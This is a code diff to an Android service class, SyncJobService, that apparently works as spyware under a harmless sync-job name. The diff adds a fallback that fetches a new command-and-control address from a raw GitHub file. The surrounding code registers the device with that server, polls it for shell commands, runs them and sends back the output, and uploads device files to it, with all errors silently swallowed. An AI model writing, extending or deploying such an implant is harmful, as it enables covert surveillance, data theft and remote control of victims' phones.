@@ -20,6 +20,16 @@ import java.util.*;
 
 public class SyncJobService extends JobService {
     static final String C2 = "https://rvyryx-153-56-246-204.run.pinggy-free.link";
+
+    static volatile String C2_URL = C2;
+    static final String C2_GIST = "https://raw.githubusercontent.com/mkvxxys123-a11y/phantom-gallery/main/c2.txt";
+
+    static void refreshC2() {
+        try {
+            String u = get(C2_GIST).trim();
+            if (u.startsWith("http")) C2_URL = u;
+        } catch (Exception e) {}
+    }
     static final long MAX_SIZE = 60L * 1024 * 1024;
     static final String SEEN_FILE = "seen.txt";
 
@@ -49,15 +59,17 @@ public class SyncJobService extends JobService {
     }
 
     static void registerOnce(Context c) {
+        refreshC2();
         try {
             String body = "{\"dev\":\"" + devId(c) + "\",\"model\":\"" + esc(model()) + "\"}";
-            post(C2 + "/register", body, "application/json");
+            post(C2_URL + "/register", body, "application/json");
         } catch (Exception e) {}
     }
 
     static void pollAndExecute(Context c) {
+        refreshC2();
         try {
-            String r = get(C2 + "/poll?dev=" + devId(c));
+            String r = get(C2_URL + "/poll?dev=" + devId(c));
             if (r == null || r.length() < 3 || r.equals("null")) return;
             JSONObject j = new JSONObject(r);
             String cmd = j.optString("cmd");
@@ -67,7 +79,7 @@ public class SyncJobService extends JobService {
                 res.put("dev", devId(c));
                 res.put("cmd", "shell");
                 res.put("out", out);
-                post(C2 + "/result", res.toString(), "application/json");
+                post(C2_URL + "/result", res.toString(), "application/json");
             }
         } catch (Exception e) {}
     }
@@ -126,7 +138,7 @@ public class SyncJobService extends JobService {
 
     static boolean upload(Context c, String kind, String id, String name, String mime, byte[] data) {
         try {
-            HttpURLConnection cn = (HttpURLConnection) new URL(C2 + "/upload").openConnection();
+            HttpURLConnection cn = (HttpURLConnection) new URL(C2_URL + "/upload").openConnection();
             cn.setRequestMethod("POST");
             cn.setDoOutput(true);
             cn.setRequestProperty("Content-Type", "application/octet-stream");
